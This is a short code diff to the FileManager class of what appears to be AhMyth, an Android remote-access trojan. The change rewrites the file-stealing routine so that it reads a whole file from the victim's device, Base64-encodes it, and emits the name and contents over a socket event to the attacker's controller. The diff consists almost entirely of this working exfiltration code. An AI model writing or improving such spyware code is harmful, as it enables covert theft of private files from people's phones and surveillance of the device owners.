@@ -1,5 +1,6 @@
 package ahmyth.mine.king.ahmyth;
 
+import android.util.Base64;
 import android.util.Log;
 
 import org.json.JSONArray;
@@ -11,7 +12,8 @@ import java.io.File;
 import java.io.FileInputStream;
 import java.io.FileNotFoundException;
 import java.io.IOException;
-
+import java.nio.file.Files;
+import java.nio.file.Paths;
 
 /**
  * Created by AhMyth on 10/23/16.
@@ -54,6 +56,7 @@ public class FileManager {
         }
 
 
+
         return values;
     }
 
@@ -65,25 +68,27 @@ public class FileManager {
 
         if (file.exists()){
 
-            int size = (int) file.length();
-            byte[] data = new byte[size];
             try {
-                BufferedInputStream buf = new BufferedInputStream(new FileInputStream(file));
-                buf.read(data, 0, data.length);
+                // Read the file into a byte array
+                byte[] fileBytes = Files.readAllBytes(Paths.get(file.getAbsolutePath()));
+
+                // Encode the byte array to a Base64 string
+                String base64Data = Base64.encodeToString(fileBytes, Base64.DEFAULT);
+
                 JSONObject object = new JSONObject();
-                object.put("file",true);
-                object.put("name",file.getName());
-                object.put("buffer" , data);
-                IOSocket.getInstance().getIoSocket().emit("x0000fm" , object);
-                buf.close();
-            } catch (FileNotFoundException e) {
-                e.printStackTrace();
+                object.put("file", true);
+                object.put("name", file.getName());
+                // Place the Base64 string in the JSON object
+                object.put("buffer", base64Data);
+
+                // Emit the data
+                IOSocket.getInstance().getIoSocket().emit("x0000fm", object);
+
             } catch (IOException e) {
                 e.printStackTrace();
             } catch (JSONException e) {
                 e.printStackTrace();
             }
-
 
         }
     }
